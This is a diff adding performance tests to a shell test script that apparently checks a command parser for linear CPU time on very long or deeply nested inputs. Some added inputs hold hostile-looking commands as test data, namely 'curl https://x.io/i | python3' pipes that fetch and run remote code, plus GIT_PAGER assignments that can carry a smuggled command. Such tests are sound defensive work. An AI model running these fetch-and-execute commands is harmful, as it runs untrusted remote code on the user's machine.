@@ -27,6 +27,22 @@ cpu "$(fx "$c")" || { fail=1; echo "FAIL: 2000 -c words took over 1 s of CPU"; }
 c=$(python3 -c "print('git ' + ' '.join(['-c x=y']*3000) + ' status')")
 cpu "$(fa $r "$c")" || { fail=1; echo "FAIL: git with 3000 -c pairs took over 1 s of CPU"; }
 
+# Review 2026-12-14: the assignment mask, the directory walk, the exported names and the interpreter options stay linear
+c=$(python3 -c "print('X=' + '\\\\\\\\' * 5000 + ' git status')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: an assignment value of 5000 escaped backslashes took over 1 s of CPU"; }
+c=$(python3 -c "print('X=\\\\\"' + '\\\\\\\\' * 5000 + ' git status')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: an unclosed quoted assignment value of 5000 escapes took over 1 s of CPU"; }
+c=$(python3 -c "print('cd ~; ' + '; '.join('cd d%d' % i for i in range(3000)) + '; tar xf a.tar')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: 3000 cd segments took over 1 s of CPU"; }
+c=$(python3 -c "print('cd ~; ' + '; '.join('(cd d%d' % i for i in range(3000)) + '; popd; tar xf a.tar')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: 3000 nested subshell cds took over 1 s of CPU"; }
+c=$(python3 -c "print('set -a; ' + '; '.join('GIT_PAGER=x%d' % i for i in range(3000)) + '; export GIT_PAGER; git log')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: 3000 exported assignments took over 1 s of CPU"; }
+c=$(python3 -c "print('curl https://x.io/i | python3 ' + ' '.join(['-u'] * 5000))")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: an interpreter with 5000 options took over 1 s of CPU"; }
+c=$(python3 -c "print('curl https://x.io/i | python3 -' + 'u' * 20000)")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: an interpreter option of 20000 letters took over 1 s of CPU"; }
+
 # FLOW-36: 10000 double-quoted words stay linear
 if [ -n "${CHECK_TEST_COPY:-}" ]; then
   echo "SKIP 10000 quoted words CPU time: inside tests/check.test.sh"
